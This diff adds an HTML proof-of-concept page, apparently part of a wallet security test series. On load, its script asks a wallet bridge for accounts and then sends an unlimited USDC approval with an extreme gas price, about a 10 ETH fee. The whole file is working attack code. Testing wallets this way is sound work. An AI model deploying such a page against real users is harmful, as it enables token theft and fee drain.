@@ -1,0 +1,29 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>poc24 gasPrice contract call</title></head>
+<body>
+<h3>poc24 — contract call with an extreme dApp-supplied gasPrice</h3>
+<pre id="log"></pre>
+<script>
+const log = (m) => { document.getElementById("log").textContent += m + "\n"; };
+const A = "0xB849E24167c39F2e78c632E556ad5A7323721ff8";
+const USDC = "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
+const SPENDER = "0x2222222222222222222222222222222222222222";
+const MAX = "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
+const data = "0x095ea7b3" + SPENDER.slice(2).padStart(64, "0") + MAX;
+let id = 2500;
+function evm(method, params) {
+  const myId = ++id;
+  jsBridge.postEvmMessage(JSON.stringify({ id: myId, method: method, params: params }));
+  log(method + " id=" + myId + " params=" + JSON.stringify(params));
+}
+function go() {
+  log("origin=" + location.origin + " bridge=" + typeof window.jsBridge);
+  evm("eth_requestAccounts", []);
+  setTimeout(function () {
+    // 100000 gwei, gas 100000 => 10 ETH fee on an approve() call
+    evm("eth_sendTransaction", [{ from: A, to: USDC, value: "0x0", data: data, gas: "0x186a0", gasPrice: "0x174876e800" }]);
+  }, 1500);
+}
+go();
+</script>
+</body></html>
